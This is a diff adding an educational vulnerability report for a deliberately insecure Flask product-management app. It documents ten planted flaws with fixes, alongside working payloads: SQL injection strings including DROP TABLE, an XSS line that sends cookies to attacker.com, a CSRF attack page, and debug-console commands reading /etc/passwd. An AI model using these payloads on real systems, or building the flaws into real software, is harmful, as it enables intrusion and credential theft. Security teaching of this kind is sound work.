@@ -1,0 +1,831 @@
+================================================================================
+SECURITY VULNERABILITIES REPORT
+Vulnerable Flask Web Application - Educational Project
+================================================================================
+Date: December 8, 2025
+Application: Product Management System
+Technology Stack: Flask (Python), SQLite, Jinja2 Templates
+================================================================================
+
+SUMMARY:
+This application contains 10 intentional security vulnerabilities for 
+educational purposes. Each vulnerability is documented below with its location,
+severity, impact, and recommended fix.
+
+================================================================================
+
+VULNERABILITY #1: HARDCODED SECRET KEY
+================================================================================
+Severity: HIGH
+Category: Cryptographic Failure
+OWASP Top 10: A02:2021 - Cryptographic Failures
+
+Location: app.py, line 6
+Code: app.secret_key = 'hardcoded_secret_key_123'
+
+Description:
+The Flask secret key is hardcoded directly in the source code. This key is 
+used to sign session cookies and should never be committed to version control
+or hardcoded in the application.
+
+Impact:
+- Session hijacking: Attackers can forge session cookies
+- Cookie tampering: Malicious users can modify session data
+- Authentication bypass: Fake sessions can be created
+- If code is leaked/published, all sessions are compromised
+
+Exploitation:
+An attacker with access to the source code can:
+1. Read the secret key
+2. Use it to generate valid session cookies
+3. Impersonate any user without credentials
+
+Recommended Fix:
+- Use environment variables: app.secret_key = os.environ.get('SECRET_KEY')
+- Generate random key: secrets.token_hex(32)
+- Use configuration management tools (AWS Secrets Manager, HashiCorp Vault)
+- Never commit secrets to version control
+
+Example Secure Code:
+import os
+import secrets
+app.secret_key = os.environ.get('SECRET_KEY') or secrets.token_hex(32)
+
+================================================================================
+
+VULNERABILITY #2: SQL INJECTION
+================================================================================
+Severity: CRITICAL
+Category: Injection Attack
+OWASP Top 10: A03:2021 - Injection
+
+Location: app.py, login route (lines 55-75)
+Code: query = f"SELECT * FROM users WHERE username = '{username}' AND password = '{hashlib.md5(password.encode()).hexdigest()}'"
+
+Description:
+User input (username) is directly concatenated into SQL query using f-string
+formatting without any sanitization or parameterization. This allows attackers
+to inject malicious SQL code.
+
+Impact:
+- Authentication bypass
+- Database extraction (all user data)
+- Database modification or deletion
+- Privilege escalation
+- Complete system compromise
+
+Exploitation Examples:
+1. Username: admin' OR '1'='1
+   Bypasses authentication by making the WHERE clause always true
+
+2. Username: admin'--
+   Comments out the password check
+
+3. Username: '; DROP TABLE users; --
+   Can delete entire database tables
+
+4. Username: ' UNION SELECT username, password, role FROM users --
+   Extracts all user credentials
+
+Testing:
+Try logging in with: username = "admin' OR '1'='1" and any password
+Result: Successful login without valid credentials
+
+Recommended Fix:
+Use parameterized queries (prepared statements):
+
+cursor.execute("SELECT * FROM users WHERE username = ? AND password = ?",
+               (username, hashlib.md5(password.encode()).hexdigest()))
+
+OR use ORM like SQLAlchemy:
+user = User.query.filter_by(username=username, password=hashed_pwd).first()
+
+================================================================================
+
+VULNERABILITY #3: WEAK PASSWORD HASHING (MD5)
+================================================================================
+Severity: HIGH
+Category: Cryptographic Failure
+OWASP Top 10: A02:2021 - Cryptographic Failures
+
+Location: app.py, multiple locations (lines 45, 46, 58)
+Code: hashlib.md5(password.encode()).hexdigest()
+
+Description:
+Passwords are hashed using MD5, which is cryptographically broken and 
+unsuitable for password storage. MD5 is extremely fast, making brute-force
+attacks trivial with modern hardware.
+
+Impact:
+- Easy password cracking using rainbow tables
+- Brute-force attacks are very fast (billions of hashes per second)
+- No protection against GPU-based cracking
+- Passwords can be recovered in seconds/minutes
+
+Example Attack:
+Hash: 21232f297a57a5a743894a0e4a801fc3
+Rainbow table lookup reveals: "admin"
+
+Current Implementation Weaknesses:
+- No salt (same password = same hash)
+- No key stretching
+- Fast computation enables brute-force
+- MD5 collisions are easily generated
+
+Recommended Fix:
+Use bcrypt, scrypt, or Argon2 with salt and proper work factor:
+
+from werkzeug.security import generate_password_hash, check_password_hash
+
+# Storing password
+hashed = generate_password_hash('password', method='pbkdf2:sha256', salt_length=16)
+
+# Verifying password
+if check_password_hash(hashed, password):
+    # Login successful
+
+OR use bcrypt:
+import bcrypt
+hashed = bcrypt.hashpw(password.encode(), bcrypt.gensalt(rounds=12))
+if bcrypt.checkpw(password.encode(), hashed):
+    # Login successful
+
+================================================================================
+
+VULNERABILITY #4: CROSS-SITE SCRIPTING (XSS)
+================================================================================
+Severity: HIGH
+Category: Injection Attack
+OWASP Top 10: A03:2021 - Injection
+
+Location: templates/dashboard.html, lines 27-28
+Code: <td>{{ product.name | safe }}</td>
+      <td>{{ product.description | safe }}</td>
+
+Description:
+The Jinja2 '|safe' filter is used, which disables automatic HTML escaping.
+User-supplied product names and descriptions are rendered directly as HTML,
+allowing JavaScript injection.
+
+Impact:
+- Session cookie theft (document.cookie)
+- Keylogging and form data theft
+- Malicious redirects
+- Defacement of the website
+- Propagation of malware
+- Account takeover
+
+Exploitation:
+1. Add product with name: <script>alert('XSS')</script>
+   Result: JavaScript executes when viewing dashboard
+
+2. Cookie theft: <script>fetch('http://attacker.com?c='+document.cookie)</script>
+   Result: Session cookies sent to attacker
+
+3. Persistent XSS: <img src=x onerror="alert('XSS')">
+   Result: Triggers on every page load
+
+4. Form hijacking: <script>document.forms[0].action='http://attacker.com'</script>
+   Result: Form submissions sent to attacker
+
+Testing:
+1. Login to application
+2. Add new product
+3. Name: <script>alert('XSS Vulnerability!')</script>
+4. View dashboard - JavaScript executes
+
+Recommended Fix:
+Remove |safe filter to enable automatic escaping:
+
+<td>{{ product.name }}</td>
+<td>{{ product.description }}</td>
+
+OR sanitize input server-side:
+from markupsafe import escape
+name = escape(request.form['name'])
+
+OR use Content Security Policy headers:
+@app.after_request
+def set_csp(response):
+    response.headers['Content-Security-Policy'] = "default-src 'self'"
+    return response
+
+================================================================================
+
+VULNERABILITY #5: INSECURE DIRECT OBJECT REFERENCE (IDOR)
+================================================================================
+Severity: HIGH
+Category: Broken Access Control
+OWASP Top 10: A01:2021 - Broken Access Control
+
+Location: app.py, edit_product route (lines 146-175)
+         app.py, delete_product route (lines 177-188)
+
+Description:
+Users can edit or delete ANY product by simply changing the product ID in the
+URL, regardless of who created it. There is no authorization check to verify
+ownership or permissions.
+
+Impact:
+- Unauthorized data modification
+- Data deletion by unauthorized users
+- Privacy violations
+- Business logic bypass
+- Horizontal privilege escalation
+
+Exploitation:
+1. User logs in and creates product with ID=5
+2. User navigates to /products/edit/5 (their product)
+3. User changes URL to /products/edit/1 (someone else's product)
+4. User can now edit/delete product they don't own
+
+Testing Steps:
+1. Login as 'user' (regular user)
+2. Create a product (note the ID)
+3. Login as 'admin' in another browser
+4. Create a product (note the ID)
+5. Back to 'user' session
+6. Try to edit admin's product by changing ID in URL
+7. Success - unauthorized access!
+
+Current Vulnerable Code:
+@app.route('/products/edit/<int:product_id>', methods=['GET', 'POST'])
+def edit_product(product_id):
+    # No check if user owns this product!
+    cursor.execute("UPDATE products SET name=?, description=?, price=? WHERE id=?",
+                  (name, description, price, product_id))
+
+Recommended Fix:
+Add ownership verification:
+
+@app.route('/products/edit/<int:product_id>', methods=['GET', 'POST'])
+def edit_product(product_id):
+    if 'username' not in session:
+        return redirect(url_for('login'))
+    
+    conn = get_db()
+    cursor = conn.cursor()
+    
+    # Verify ownership or admin privilege
+    cursor.execute("SELECT * FROM products WHERE id=?", (product_id,))
+    product = cursor.fetchone()
+    
+    if not product:
+        flash('Product not found!', 'error')
+        return redirect(url_for('dashboard'))
+    
+    # Check if user owns the product or is admin
+    if product['created_by'] != session['username'] and session.get('role') != 'admin':
+        flash('Unauthorized access!', 'error')
+        return redirect(url_for('dashboard'))
+    
+    # Continue with edit...
+
+================================================================================
+
+VULNERABILITY #6: MISSING CSRF PROTECTION
+================================================================================
+Severity: MEDIUM
+Category: Cross-Site Request Forgery
+OWASP Top 10: A01:2021 - Broken Access Control
+
+Location: All forms throughout the application
+Affected routes:
+- /login
+- /products/add
+- /products/edit/<id>
+- /products/delete/<id> (GET request, even worse!)
+
+Description:
+No CSRF tokens are implemented in any forms. Additionally, the delete action
+uses a GET request, which is particularly dangerous as it can be triggered
+by simply visiting a URL.
+
+Impact:
+- Unauthorized actions performed on behalf of authenticated users
+- Account takeover when combined with other vulnerabilities
+- Unwanted purchases or transactions
+- Data modification without user consent
+- Email/password changes by attackers
+
+Exploitation Example:
+Attacker creates malicious page:
+<html>
+<body>
+<img src="http://vulnerable-app.com/products/delete/1">
+<form action="http://vulnerable-app.com/products/add" method="POST">
+    <input type="hidden" name="name" value="Hacked Product">
+    <input type="hidden" name="description" value="You've been hacked">
+    <input type="hidden" name="price" value="999999">
+</form>
+<script>document.forms[0].submit();</script>
+</body>
+</html>
+
+When logged-in user visits this page:
+1. Product #1 is deleted
+2. Malicious product is added
+3. User never clicked anything!
+
+Testing:
+Create HTML file with:
+<a href="http://localhost:5000/products/delete/1">Click here</a>
+
+If user is logged in and clicks link, product is deleted without confirmation!
+
+Recommended Fix:
+1. Use Flask-WTF for CSRF protection:
+
+from flask_wtf.csrf import CSRFProtect
+csrf = CSRFProtect(app)
+
+2. Add CSRF token to forms:
+
+<form method="POST">
+    {{ form.csrf_token }}
+    <!-- other fields -->
+</form>
+
+3. Use POST for all state-changing operations:
+
+@app.route('/products/delete/<int:product_id>', methods=['POST'])
+def delete_product(product_id):
+    # Delete logic
+
+4. Add CSRF token to AJAX requests:
+
+var csrfToken = document.querySelector('meta[name="csrf-token"]').content;
+fetch('/api/endpoint', {
+    method: 'POST',
+    headers: {
+        'X-CSRFToken': csrfToken
+    }
+});
+
+================================================================================
+
+VULNERABILITY #7: MISSING ROLE-BASED ACCESS CONTROL (RBAC)
+================================================================================
+Severity: MEDIUM
+Category: Broken Access Control
+OWASP Top 10: A01:2021 - Broken Access Control
+
+Location: app.py, lines 114-142 (add_product, edit_product, delete_product)
+
+Description:
+The application has two user roles ('admin' and 'user') but doesn't enforce
+any role-based restrictions. Regular users can perform administrative actions
+like adding, editing, and deleting products.
+
+Impact:
+- Privilege escalation
+- Unauthorized data manipulation
+- Business logic bypass
+- Compliance violations
+- Data integrity issues
+
+Current Implementation:
+# VULNERABILITY 5: No role-based access control
+# Any logged-in user can add products, even if they shouldn't
+
+if request.method == 'POST':
+    # No role check here!
+    # Both admin and regular user can add products
+
+Expected Behavior:
+- 'user' role: Read-only access (view products)
+- 'admin' role: Full CRUD access (create, read, update, delete)
+
+Testing:
+1. Login as 'user'
+2. Navigate to "Add Product"
+3. Successfully add a product (should be denied!)
+4. Edit any product (should be denied!)
+5. Delete any product (should be denied!)
+
+Recommended Fix:
+Create a decorator for role checking:
+
+from functools import wraps
+
+def admin_required(f):
+    @wraps(f)
+    def decorated_function(*args, **kwargs):
+        if 'role' not in session or session['role'] != 'admin':
+            flash('Admin access required!', 'error')
+            return redirect(url_for('dashboard'))
+        return f(*args, **kwargs)
+    return decorated_function
+
+# Apply to protected routes
+@app.route('/products/add', methods=['GET', 'POST'])
+@admin_required
+def add_product():
+    # Only admins can access this
+
+Alternative: Check role in route
+@app.route('/products/add', methods=['GET', 'POST'])
+def add_product():
+    if 'username' not in session:
+        return redirect(url_for('login'))
+    
+    if session.get('role') != 'admin':
+        flash('Unauthorized! Admin access required.', 'error')
+        return redirect(url_for('dashboard'))
+    
+    # Continue with add logic...
+
+================================================================================
+
+VULNERABILITY #8: DEBUG MODE ENABLED IN PRODUCTION
+================================================================================
+Severity: CRITICAL
+Category: Security Misconfiguration
+OWASP Top 10: A05:2021 - Security Misconfiguration
+
+Location: app.py, line 206
+Code: app.run(debug=True, host='0.0.0.0', port=5000)
+
+Description:
+Flask's debug mode is enabled, which exposes the interactive debugger and
+detailed error messages. This provides attackers with extensive information
+about the application's internals.
+
+Impact:
+- Remote Code Execution (RCE) via debug console
+- Information disclosure (source code, file paths, environment variables)
+- Stack traces reveal application structure
+- Interactive debugger allows arbitrary Python code execution
+- Automatic reloading may cause resource issues
+
+Debug Console Features Available to Attackers:
+1. Full Python interpreter
+2. Access to application context
+3. File system access
+4. Database access
+5. Environment variables
+6. Ability to modify application state
+
+Exploitation:
+1. Trigger any error (e.g., visit /products/edit/99999)
+2. Click on terminal icon in error page
+3. Enter PIN (can be bypassed with vulnerabilities)
+4. Execute arbitrary Python code:
+   >>> import os
+   >>> os.system('whoami')
+   >>> User.query.all()  # Access database
+   >>> open('/etc/passwd').read()  # Read system files
+
+Additional Risk - Host 0.0.0.0:
+Binding to 0.0.0.0 exposes the application to ALL network interfaces,
+making it accessible from external networks, not just localhost.
+
+Recommended Fix:
+1. NEVER enable debug mode in production:
+
+if __name__ == '__main__':
+    app.run(debug=False, host='127.0.0.1', port=5000)
+
+2. Use environment-based configuration:
+
+import os
+DEBUG = os.environ.get('FLASK_DEBUG', 'False') == 'True'
+app.run(debug=DEBUG, host='127.0.0.1')
+
+3. Use proper WSGI server for production:
+
+# Production deployment with Gunicorn
+gunicorn -w 4 -b 127.0.0.1:5000 app:app
+
+# Or with uWSGI
+uwsgi --http 127.0.0.1:5000 --wsgi-file app.py --callable app
+
+4. Implement proper error handling:
+
+@app.errorhandler(500)
+def internal_error(error):
+    return render_template('500.html'), 500
+
+@app.errorhandler(404)
+def not_found(error):
+    return render_template('404.html'), 404
+
+================================================================================
+
+VULNERABILITY #9: NO INPUT VALIDATION
+================================================================================
+Severity: MEDIUM
+Category: Input Validation Failure
+OWASP Top 10: A03:2021 - Injection
+
+Location: All form handlers (add_product, edit_product, login)
+
+Description:
+No server-side validation is performed on user inputs. The application accepts
+any data without checking:
+- Length/size constraints
+- Data type validation
+- Format validation
+- Range checking
+- Business logic validation
+
+Impact:
+- Database corruption
+- Application crashes
+- Buffer overflow (in extreme cases)
+- Business logic bypass
+- Poor data quality
+- Storage exhaustion
+
+Examples of Missing Validation:
+1. Product price can be negative: price = -999999
+2. Product name can be 1000000 characters long
+3. Empty descriptions accepted
+4. Special characters not sanitized
+5. Email format not validated
+6. No uniqueness checks
+
+Potential Exploits:
+1. Submit price as string "abc" - causes type error
+2. Submit extremely long name (100000 chars) - database issues
+3. Submit negative price - business logic broken
+4. Submit price as 0.0000000001 - precision issues
+
+Testing:
+1. Add product with price: -500
+2. Add product with name: 10000 "A" characters
+3. Add product with description: SQL injection attempts
+4. All accepted without validation!
+
+Recommended Fix:
+Implement comprehensive validation:
+
+from wtforms import Form, StringField, FloatField, TextAreaField
+from wtforms.validators import DataRequired, Length, NumberRange
+
+class ProductForm(Form):
+    name = StringField('Name', validators=[
+        DataRequired(),
+        Length(min=1, max=100, message='Name must be 1-100 characters')
+    ])
+    description = TextAreaField('Description', validators=[
+        DataRequired(),
+        Length(min=10, max=1000, message='Description must be 10-1000 characters')
+    ])
+    price = FloatField('Price', validators=[
+        DataRequired(),
+        NumberRange(min=0.01, max=999999.99, message='Price must be positive')
+    ])
+
+# In route
+@app.route('/products/add', methods=['GET', 'POST'])
+def add_product():
+    form = ProductForm(request.form)
+    if request.method == 'POST' and form.validate():
+        # Process valid data
+        name = form.name.data
+        description = form.description.data
+        price = form.price.data
+    else:
+        # Show validation errors
+        for field, errors in form.errors.items():
+            for error in errors:
+                flash(f'{field}: {error}', 'error')
+
+Manual validation example:
+def validate_product(name, description, price):
+    errors = []
+    
+    if not name or len(name) > 100:
+        errors.append('Name must be 1-100 characters')
+    
+    if not description or len(description) > 1000:
+        errors.append('Description must be 1-1000 characters')
+    
+    try:
+        price = float(price)
+        if price <= 0:
+            errors.append('Price must be positive')
+    except ValueError:
+        errors.append('Price must be a valid number')
+    
+    return errors
+
+================================================================================
+
+VULNERABILITY #10: SENSITIVE DATA EXPOSURE
+================================================================================
+Severity: MEDIUM
+Category: Sensitive Data Exposure
+OWASP Top 10: A02:2021 - Cryptographic Failures
+
+Location: Multiple locations throughout application
+
+Description:
+The application exposes sensitive information in various ways:
+
+1. Database file in project directory (vulnerable_app.db)
+   - Not excluded from version control
+   - Contains all user passwords (even if hashed)
+   - Easily accessible if .git folder exposed
+
+2. Error messages reveal too much information
+   - SQL query structure exposed
+   - File paths disclosed
+   - Python stack traces shown
+
+3. Session data not encrypted
+   - Session cookies contain user role and username
+   - Easy to decode and manipulate
+
+4. No HTTPS enforcement
+   - Credentials sent in plain text
+   - Session cookies can be intercepted
+
+5. Verbose logging in production
+   - SQL queries logged to console
+   - User inputs logged (including passwords)
+
+Impact:
+- Credential theft via network sniffing
+- Session hijacking
+- Information gathering for targeted attacks
+- Privacy violations
+- Compliance violations (GDPR, PCI-DSS)
+
+Exposed Information Examples:
+1. Error page shows: Full file path, Python version, library versions
+2. SQL errors reveal: Table structure, column names, query logic
+3. Session cookie contains: {'username': 'admin', 'role': 'admin'} in base64
+4. Console logs show: All SQL queries executed
+5. Git repository contains: Database with all user data
+
+Recommended Fix:
+1. Add .gitignore file:
+
+*.db
+*.pyc
+__pycache__/
+.env
+venv/
+*.log
+
+2. Encrypt database:
+from sqlcipher3 import dbapi2 as sqlite3
+conn = sqlite3.connect('database.db')
+conn.execute("PRAGMA key='encryption-key'")
+
+3. Use secure session management:
+from flask_session import Session
+app.config['SESSION_TYPE'] = 'filesystem'
+app.config['SESSION_COOKIE_SECURE'] = True
+app.config['SESSION_COOKIE_HTTPONLY'] = True
+app.config['SESSION_COOKIE_SAMESITE'] = 'Lax'
+
+4. Implement proper error handling:
+@app.errorhandler(Exception)
+def handle_error(e):
+    app.logger.error(f'Error: {str(e)}')
+    return render_template('error.html', 
+                         message='An error occurred'), 500
+
+5. Force HTTPS:
+from flask_talisman import Talisman
+Talisman(app, force_https=True)
+
+6. Implement rate limiting:
+from flask_limiter import Limiter
+limiter = Limiter(app, key_func=lambda: request.remote_addr)
+
+@app.route('/login', methods=['POST'])
+@limiter.limit("5 per minute")
+def login():
+    # Login logic
+
+================================================================================
+
+ADDITIONAL SECURITY CONCERNS
+================================================================================
+
+1. NO SESSION TIMEOUT
+   - Sessions never expire
+   - Old cookies remain valid indefinitely
+   - Fix: app.config['PERMANENT_SESSION_LIFETIME'] = timedelta(minutes=30)
+
+2. NO RATE LIMITING
+   - Brute force attacks possible
+   - API abuse possible
+   - Fix: Use Flask-Limiter
+
+3. NO LOGGING/MONITORING
+   - Security incidents not detected
+   - No audit trail
+   - Fix: Implement proper logging with rotation
+
+4. NO PASSWORD COMPLEXITY REQUIREMENTS
+   - Weak passwords accepted ("user", "123")
+   - No minimum length
+   - Fix: Implement password policy
+
+5. NO ACCOUNT LOCKOUT
+   - Unlimited login attempts
+   - Brute force easy
+   - Fix: Lock account after 5 failed attempts
+
+6. MISSING SECURITY HEADERS
+   - No X-Frame-Options (clickjacking possible)
+   - No X-Content-Type-Options
+   - No X-XSS-Protection
+   - Fix: Use Flask-Talisman or Flask-SeaSurf
+
+================================================================================
+
+TESTING CHECKLIST
+================================================================================
+
+SQL Injection Tests:
+[ ] Login with: admin' OR '1'='1
+[ ] Login with: admin'--
+[ ] Username: '; DROP TABLE users; --
+
+XSS Tests:
+[ ] Product name: <script>alert('XSS')</script>
+[ ] Product name: <img src=x onerror="alert('XSS')">
+[ ] Description: <svg/onload=alert('XSS')>
+
+IDOR Tests:
+[ ] Edit product with different ID
+[ ] Delete product created by another user
+[ ] Access /products/edit/999999
+
+CSRF Tests:
+[ ] Create external page with form submission
+[ ] Test delete via GET request from external link
+
+Authentication Tests:
+[ ] Brute force login (no rate limit)
+[ ] Session hijacking (predictable cookies)
+[ ] Access protected routes without login
+
+Authorization Tests:
+[ ] Regular user adding products
+[ ] Regular user deleting products
+[ ] Regular user accessing admin functions
+
+Input Validation Tests:
+[ ] Negative price values
+[ ] Extremely long product names
+[ ] Empty required fields
+[ ] Special characters in all fields
+
+================================================================================
+
+REMEDIATION PRIORITY
+================================================================================
+
+CRITICAL (Fix Immediately):
+1. SQL Injection - Can compromise entire database
+2. Debug Mode Enabled - Remote code execution possible
+
+HIGH (Fix Soon):
+3. Weak Password Hashing - Passwords easily cracked
+4. XSS Vulnerability - Session theft possible
+5. IDOR - Unauthorized data access
+6. Hardcoded Secret Key - Session hijacking
+
+MEDIUM (Fix When Possible):
+7. Missing CSRF Protection - Unauthorized actions
+8. Missing RBAC - Privilege escalation
+9. No Input Validation - Data integrity issues
+10. Sensitive Data Exposure - Information leakage
+
+================================================================================
+
+SECURE DEVELOPMENT RECOMMENDATIONS
+================================================================================
+
+1. Use established frameworks (Django, Flask with extensions)
+2. Follow OWASP guidelines
+3. Implement defense in depth
+4. Use security linters (Bandit, Safety)
+5. Conduct regular security audits
+6. Keep dependencies updated
+7. Use static application security testing (SAST)
+8. Implement dynamic application security testing (DAST)
+9. Follow principle of least privilege
+10. Never trust user input
+
+================================================================================
+
+REFERENCES
+================================================================================
+
+OWASP Top 10 2021: https://owasp.org/www-project-top-ten/
+Flask Security Best Practices: https://flask.palletsprojects.com/en/latest/security/
+CWE Top 25: https://cwe.mitre.org/top25/
+NIST Cybersecurity Framework: https://www.nist.gov/cyberframework
+PCI-DSS Requirements: https://www.pcisecuritystandards.org/
+
+================================================================================
+END OF VULNERABILITY REPORT
+================================================================================
